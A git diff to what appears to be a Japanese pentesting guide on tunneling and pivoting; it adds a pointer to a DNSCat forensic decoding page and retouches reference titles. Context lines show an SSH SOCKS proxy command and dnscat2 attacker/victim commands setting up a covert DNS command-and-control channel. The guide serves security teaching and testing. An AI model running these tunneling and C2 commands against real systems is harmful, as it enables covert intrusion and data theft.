@@ -676,6 +676,8 @@ ssh <user>@1.1.1.2 -C -c blowfish-cbc,arcfour -o CompressionLevel=9 -D 1080
 
 Dnscat2はDNSを介して暗号化されたコマンド＆コントロールチャネルを確立します。以下のサーバーおよびクライアントのコマンドは、文書化された使用方法に従っています。<sup>[[32]](#references)</sup>
 
+一方、**暗号化されていないDNSCatの情報窃取**をキャプチャした場合は、[DNSCatのPCAPデコードとストリーム復元](../generic-methodologies-and-resources/basic-forensic-methodology/pcap-inspection/dnscat-exfiltration.md)を参照してください。このフォレンジックのワークフローには、暗号化トンネルのセットアップとは異なる前提条件があります。
+
 ```bash
 attacker> ruby ./dnscat2.rb tunneldomain.com
 victim> ./dnscat2 tunneldomain.com
@@ -1055,19 +1057,19 @@ Check Pointは、ShadowPadのIISモジュールが`HttpAddUrl`を通じてURLプ
 - [1] [影に潜む脅威：QEMU仮想化を介した covert トンネル](https://trustedsec.com/blog/hiding-in-the-shadows-covert-tunnels-via-qemu-virtualization)
 - [2] [チェック・ポイント・リサーチ – ToolShell以前：Storm-2603の過去のランサムウェア活動を探る](https://research.checkpoint.com/2025/before-toolshell-exploring-storm-2603s-previous-ransomware-operations/)
 - [3] [チェック・ポイント・リサーチ – Ink Dragonの内部：ステルス性の高い攻撃作戦のリレーネットワークと内部構造を解明](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
-- [4] [Evil-WinRM README](https://raw.githubusercontent.com/Hackplayers/evil-winrm/master/README.md)
+- [4] [Evil-WinRM の README](https://raw.githubusercontent.com/Hackplayers/evil-winrm/master/README.md)
 - [5] [Nmapリファレンスガイド：ファイアウォール／IDSの制限を回避する](https://nmap.org/book/man-bypass-firewalls-ids.html)
 - [6] [OpenBSD sshマニュアル](https://man.openbsd.org/ssh)
 - [7] [OpenBSD sshd_configマニュアル](https://man.openbsd.org/sshd_config)
 - [8] [OpenSSH 9.6リリースノート](https://www.openssh.org/txt/release-9.6)
-- [9] [sshuttle README](https://raw.githubusercontent.com/sshuttle/sshuttle/master/README.rst)
+- [9] [sshuttle の README](https://raw.githubusercontent.com/sshuttle/sshuttle/master/README.rst)
 - [10] [Metasploit：Metasploitでのピボット](https://docs.metasploit.com/docs/using-metasploit/intermediate/pivoting-in-metasploit.html)
 - [11] [Metasploit socks_proxyモジュールのドキュメント](https://raw.githubusercontent.com/rapid7/metasploit-framework/master/documentation/modules/auxiliary/server/socks_proxy.md)
 - [12] [Metasploit autorouteモジュールのドキュメント](https://raw.githubusercontent.com/rapid7/metasploit-framework/master/documentation/modules/post/multi/manage/autoroute.md)
 - [13] [Cobalt Strike：SOCKSプロキシ](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/pivoting_socks-proxy.htm)
 - [14] [Cobalt Strike：リバースポートフォワード](https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics/pivoting_reverse-port-forward.htm)
 - [15] [reGeorg README](https://raw.githubusercontent.com/sensepost/reGeorg/master/README.md)
-- [16] [Chisel README](https://raw.githubusercontent.com/jpillora/chisel/master/README.md)
+- [16] [Chisel の README](https://raw.githubusercontent.com/jpillora/chisel/master/README.md)
 - [17] [Ligolo-ngクイックスタート](https://docs.ligolo.ng/Quickstart/)
 - [18] [Ligolo-ngリスナー](https://docs.ligolo.ng/Listeners/)
 - [19] [Ligolo-ngローカルホスト](https://docs.ligolo.ng/Localhost/)
